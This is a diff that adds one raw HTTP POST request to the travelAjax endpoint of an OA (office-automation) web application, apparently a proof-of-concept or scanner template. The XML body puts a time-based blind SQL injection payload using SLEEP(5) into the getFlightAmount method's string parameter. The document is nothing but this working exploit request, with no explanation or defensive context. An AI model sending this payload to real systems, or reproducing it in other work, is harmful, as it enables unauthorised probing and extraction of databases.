@@ -1,0 +1,7 @@
+POST /OAapp/bfapp/buffalo/travelAjax HTTP/1.1
+Content-Type: text/xml;charset=UTF-8
+
+<buffalo-call>
+<method>getFlightAmount</method>
+<string>-1' AND (SELECT 8445 FROM (SELECT(SLEEP(5)))VlEC) AND 'iUle'='iUle</string>
+</buffalo-call>
